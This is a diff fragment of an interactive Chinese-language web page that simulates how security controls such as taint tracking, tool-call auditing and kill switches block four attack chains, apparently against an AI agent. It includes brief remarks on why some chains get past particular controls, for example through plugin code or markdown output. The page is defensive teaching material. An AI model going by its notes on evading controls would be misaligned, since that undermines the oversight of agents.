+  function resetRun() { stop(); run.idx = -1; lastTok = -1; run.finished = false; $('live').textContent = ''; renderAll(true); }
+  function step() {
+    if (run.finished) return;
+    var o = outcome(cur, enabled);
+    run.idx++;
+    var s = cur.stages[run.idx], msg = '第 ' + (run.idx + 1) + ' 步：' + s.t + '。';
+    if (run.idx >= o.end) {
+      run.finished = true; stop();
+      msg += o.blocked ? ' 在第 ' + (o.at + 1) + ' 步被 ' + o.by.map(ctlName).join('、') + ' 拦截。' : ' 攻击链完成。影响：' + cur.impact;
+    } else if (o.detected && run.idx === cur.detect.stage) {
+      msg += ' 已发生，' + cur.detect.at + '被检测。';
+    }
+    $('live').textContent = msg;
+    renderAll(false);
+  }
+  function play() {
+    if (run.timer) { stop(); renderAll(false); return; }
+    if (run.finished) resetRun();
+    step();
+    if (run.finished) return;
+    run.timer = setInterval(function () { step(); if (run.finished) stop(); renderAll(false); }, reduce ? 700 : 1100);
+    renderAll(false);
+  }
+
+  /* 概览表 */
+  function renderOverview() {
+    var h = '<thead><tr><th>场景</th><th>结果</th><th>检测</th><th>影响</th></tr></thead><tbody>';
+    SCENARIOS.forEach(function (sc) {
+      var o = outcome(sc, enabled);
+      var res = o.blocked ? '第 ' + (o.at + 1) + ' 步拦截' : '攻击完成';
+      var det = o.blocked ? (o.logged ? '已记录' : '—') : (o.detected ? sc.detect.at : '未检测');
+      var imp = o.blocked ? '无' : (o.respFast ? '已限制' : '完全发生');
+      h += '<tr><td>' + sc.id + ' · ' + esc(sc.short) + '</td><td class="' + (o.blocked ? 'res-ok' : 'res-bad') + '">' + res + '</td><td>' + det + '</td><td>' + imp + '</td></tr>';
+    });
+    $('overview').innerHTML = h + '</tbody>';
+  }
+
+  /* 纵深防御矩阵 */
+  function renderMatrix() {
+    var h = '<thead><tr><th>单独启用的控制</th>' + SCENARIOS.map(function (s) { return '<th>' + s.id + '</th>'; }).join('') + '<th>漏掉</th></tr></thead><tbody>';
+    CTRLS.forEach(function (c) {
+      var miss = 0;
+      h += '<tr><td>' + esc(c.name) + ' <span class="pill ' + phaseCls(c.phase) + '">' + c.phase + '</span></td>';
+      SCENARIOS.forEach(function (sc) {
+        var o = outcome(sc, [c.id]);
+        if (o.blocked) h += '<td class="m-b">第 ' + (o.at + 1) + ' 步</td>';
+        else { miss++; h += c.kind === 'detect' ? '<td class="m-d">检测</td>' : c.kind === 'respond' ? '<td class="m-r">限损*</td>' : '<td class="m-n">—</td>'; }
+      });
+      h += '<td class="num">' + miss + ' / 4</td></tr>';
+    });
+    $('matrix').innerHTML = h + '</tbody>';
+    var rec = minimalSet(1), deep = minimalSet(2);
+    var t = '<ul>';
+    t += '<li>没有一个控制能单独拦截全部 4 个场景。拦截面最广的“污点跟踪”覆盖 A 和 D，但对 B 无效：插件是代码，不经过模型。对 C 也无效：生成 markdown 不是工具调用。</li>';
+    t += '<li>每个场景至少有 2 个拦截点：' + SCENARIOS.map(function (sc) { return sc.id + '（' + blockersOf(sc).map(function (x) { return ctlName(x.id); }).join('、') + '）'; }).join('；') + '。</li>';
+    t += '<li><strong>推荐组合（最小）：</strong>' + rec.map(ctlName).join(' + ') + '。共 ' + rec.length + ' 项，拦截全部 4 个场景，但每个场景只有 1 个拦截点。该控制配置错误或被绕过时，攻击直接成功。</li>';
+    t += '<li><strong>纵深组合：</strong>' + deep.map(ctlName).join(' + ') + ' + 工具调用审计与检测规则 + 凭证吊销与熔断开关。每个场景有 ≥ 2 个独立拦截点；拦截全部失效时，观测和响应仍能缩短发现时间、限制影响。</li>';
+    t += '<li>* 响应控制需要检测信号触发。单独启用时，只能在外部通报后处置，限损效果很小。</li>';
+    t += '</ul>';
+    $('depthText').innerHTML = t;
+  }
+
+  $('btnPlay').addEventListener('click', play);
+  $('btnStep').addEventListener('click', function () { stop(); step(); });
+  $('btnReset').addEventListener('click', resetRun);
+  $('btnRec').addEventListener('click', function () {
+    enabled = minimalSet(1).slice(); syncChecks(); save(); resetRun(); renderOverview();
+    $('recNote').textContent = '已启用最小组合：' + enabled.map(ctlName).join('、') + '。4 个场景全部被拦截。建议再启用观测和响应控制，见页面底部。';
+  });
+  $('btnDeep').addEventListener('click', function () {
+    enabled = minimalSet(2).concat(['det-audit', 'det-kill']); syncChecks(); save(); resetRun(); renderOverview();
+    $('recNote').textContent = '已启用纵深组合：每个场景有 ≥ 2 个拦截点，并启用观测和响应。';
+  });
+  $('btnNone').addEventListener('click', function () { enabled = []; syncChecks(); save(); resetRun(); renderOverview(); $('recNote').textContent = ''; });
+
+  var rt = null;
+  window.addEventListener('resize', function () { clearTimeout(rt); rt = setTimeout(function () { var h = layout().horiz; if (!geo || h !== geo.horiz) drawPath(); }, 150); });
+
+  buildTabs(); buildCtls(); renderOverview(); renderMatrix(); resetRun();
+})();
+</script>
+<script>(function(){document.addEventListener('click',function(e){var a=e.target.closest&&e.target.closest('a[href]');if(!a)return;var h=a.getAttribute('href');if(/\.md(#|$)/.test(h)){e.preventDefault();window.parent.postMessage({cexNavMd:h},'*');}});})();</script>
+</body>
+</html>
